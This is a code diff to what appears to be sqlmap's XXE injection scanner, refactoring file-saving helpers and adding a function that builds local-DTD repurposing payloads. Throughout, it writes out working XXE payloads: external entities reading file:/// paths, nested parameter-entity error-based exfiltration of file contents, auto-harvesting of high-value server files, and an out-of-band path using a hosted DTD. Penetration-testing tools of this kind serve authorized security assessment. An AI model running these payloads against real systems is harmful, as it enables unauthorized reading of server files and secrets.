@@ -9,11 +9,9 @@ import re
 import time
 
 from lib.core.common import beep
-from lib.core.common import dataToOutFile
 from lib.core.common import randomStr
 from lib.core.common import readInput
 from lib.core.common import singleTimeWarnMessage
-from lib.core.convert import getBytes
 from lib.core.convert import getText
 from lib.core.convert import getUnicode
 from lib.core.convert import htmlUnescape
@@ -41,6 +39,10 @@ from lib.core.settings import XXE_TIME_THRESHOLD
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.request.connect import Connect as Request
 from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFile
+from lib.utils.nonsql import saveFile
+from lib.utils.nonsql import storeAbility
+from lib.utils.nonsql import storeFinding
 from lib.utils.xrange import xrange
 from thirdparty.six.moves import urllib as _urllib
 
@@ -355,26 +357,9 @@ def _report(title, payload, vulnType="XXE injection"):
         beep()
     place = conf.method or HTTPMETHOD.POST
     conf.dumper.singleString("---\nParameter: XML body (%s)\n    Type: %s\n    Title: %s\n    Payload: %s\n---" % (place, vulnType, title, payload))
-
-
-def _saveFileRead(remoteFile, content):
-    """Save an XXE-read file to the output directory (parity with '--file-read') and
-    return its local path, or None if it could not be written."""
-    try:
-        return dataToOutFile(remoteFile, getBytes(content))
-    except Exception as ex:
-        logger.debug("could not save XXE-read file to disk: %s" % getUnicode(ex))
-        return None
-
-
-def _dumpFileRead(remoteFile, content):
-    """Save a single XXE-read file and list it; fall back to a console dump if the
-    file cannot be written."""
-    localPath = _saveFileRead(remoteFile, content)
-    if localPath:
-        conf.dumper.rFile([localPath])
-    else:
-        conf.dumper.singleString("XXE file read ('%s'):\n%s" % (remoteFile, content))
+    storeFinding("XML body", None, vulnType, title, payload)
+    if vulnType == "XXE injection":
+        storeAbility("file")
 
 
 def _harvestFiles(xml, rootName):
@@ -637,21 +622,37 @@ def _tryError(xml, rootName):
     return None, page
 
 
+def _localDtdPayloads(xml, rootName, dtdPath, entName, content):
+    """Payloads which redefine the parameter entity of an on-disk DTD, as tuples with the part that loads it (used for
+    the negative control). libxml refuses the content being referenced from inside of the document (i.e. "PEReferences
+    forbidden in internal subset"), hence the second one, where the very same DTD is the external one"""
+
+    # Note: that one is being used inside of a declaration (i.e. <!ELEMENT name (%constant;)>), hence it has to be closed first
+    if entName == "constant":
+        content = "aaa)>%s<!ELEMENT aa (bb" % content
+
+    entity = "<!ENTITY %% %s '%s'>" % (entName, content)
+    yield _buildDoctype(xml, rootName, '<!ENTITY %% local_dtd SYSTEM "%s">\n%s\n%%local_dtd;' % (dtdPath, entity)), "%local_dtd;"
+
+    doctype = _scanDoctype(xml)
+    if not doctype or doctype["subsetOpen"] is None:
+        reference = ' SYSTEM "%s"' % dtdPath
+        if doctype:
+            xml = xml[:doctype["start"]] + xml[doctype["end"]:]
+        yield _buildDoctype(xml, rootName, entity).replace("<!DOCTYPE %s" % rootName, "<!DOCTYPE %s%s" % (rootName, reference), 1), reference
+
+
 def _tryLocalDtd(xml, rootName):
     """T3b no-egress error-based: repurpose an on-disk DTD, redefine one of its
     parameter entities to load a sentinel path, and read the sentinel back out of
     the resulting parser error - no outbound network required."""
 
     for dtdPath, entName in XXE_LOCAL_DTDS:
-        subset = (
-            '<!ENTITY %% local_dtd SYSTEM "%s">\n'
-            "<!ENTITY %% %s '<!ENTITY &#x25; xxe SYSTEM \"file:///%s/nonexistent\">&#x25;xxe;'>\n"
-            "%%local_dtd;"
-        ) % (dtdPath, entName, SENTINEL)
-        payload = _buildDoctype(xml, rootName, subset)
-        page = _send(payload)
-        if SENTINEL in page and not _echoed(page) and not _unreferenced(payload, "%local_dtd;"):
-            return payload, page
+        content = '<!ENTITY &#x25; xxe SYSTEM "file:///%s/nonexistent">&#x25;xxe;' % SENTINEL
+        for payload, reference in _localDtdPayloads(xml, rootName, dtdPath, entName, content):
+            page = _send(payload)
+            if SENTINEL in page and not _echoed(page) and not _unreferenced(payload, reference):
+                return payload, page
     return None, ""
 
 
@@ -700,12 +701,11 @@ def _tryErrorExfil(xml, rootName, errorChannel=False):
             inner = ('<!ENTITY &#x25; file SYSTEM "%s">'
                      '<!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///%s/&#x25;file;&#x27;>">'
                      '&#x25;eval;&#x25;error;') % (systemId, marker)
-            subset = '<!ENTITY %% local_dtd SYSTEM "%s">\n<!ENTITY %% %s \'%s\'>\n%%local_dtd;' % (dtdPath, entName, inner)
-            payload = _buildDoctype(xml, rootName, subset)
-            content = _extract(_send(payload), isB64)
-            # Note: without the reference nothing is being read (i.e. page just repeats parts of the request)
-            if content and marker not in getUnicode(_send(payload.replace("%local_dtd;", ""))):
-                return content, fileName
+            for payload, reference in _localDtdPayloads(xml, rootName, dtdPath, entName, inner):
+                content = _extract(_send(payload), isB64)
+                # Note: without the reference nothing is being read (i.e. page just repeats parts of the request)
+                if content and marker not in getUnicode(_send(payload.replace(reference, ""))):
+                    return content, fileName
 
     # (b) DTD we host on the exfil service - egress + verbose errors (third party):
     # skip on a blind target (no error channel) and without explicit OOB consent
@@ -986,7 +986,7 @@ def xxeScan():
                 found = True
                 logger.info("in-band XXE file read of '%s' succeeded" % conf.fileRead)
                 _report("In-band file read ('%s')" % conf.fileRead, readPayload)
-                _dumpFileRead(conf.fileRead, content)
+                reportFile("XXE", conf.fileRead, content)
         else:
             # No targeted '--file-read': AUTO-HARVEST a curated set of high-value files (the data
             # stays in the response, no third party). `--xxe` is an auxiliary, self-contained switch
@@ -1003,7 +1003,7 @@ def xxeScan():
                 saved = []
                 for path, content, _ in harvested:
                     logger.info("read remote file '%s' (%d bytes)" % (path, len(content)))
-                    localPath = _saveFileRead(path, content)
+                    localPath = saveFile(path, content)
                     if localPath:
                         saved.append(localPath)
                     else:
@@ -1060,7 +1060,7 @@ def xxeScan():
             found = True
             logger.info("error-based in-band XXE file read of '%s' succeeded" % fileName)
             _report("Error-based in-band file read ('%s')" % fileName, "<error-based exfiltration of '%s'>" % fileName)
-            _dumpFileRead(fileName, content)
+            reportFile("XXE", fileName, content)
 
     # T4: XInclude fallback (no DOCTYPE/entity control needed). Reflection never latched a location
     # here, so sweep the leaf text nodes (a schema-rejected or non-parsed first leaf otherwise hides it).
@@ -1106,7 +1106,7 @@ def xxeScan():
                 if exfil["content"]:
                     logger.info("blind XXE out-of-band file read of '%s' succeeded" % exfil["filename"])
                     _report("Out-of-band blind file read ('%s')" % exfil["filename"], exfil["payload"])
-                    _dumpFileRead(exfil["filename"], exfil["content"])
+                    reportFile("XXE", exfil["filename"], exfil["content"])
                 else:
                     logger.info("blind XXE confirmed (out-of-band, target fetched the hosted DTD)")
                     _report("Out-of-band blind (hosted-DTD callback)", exfil["payload"])
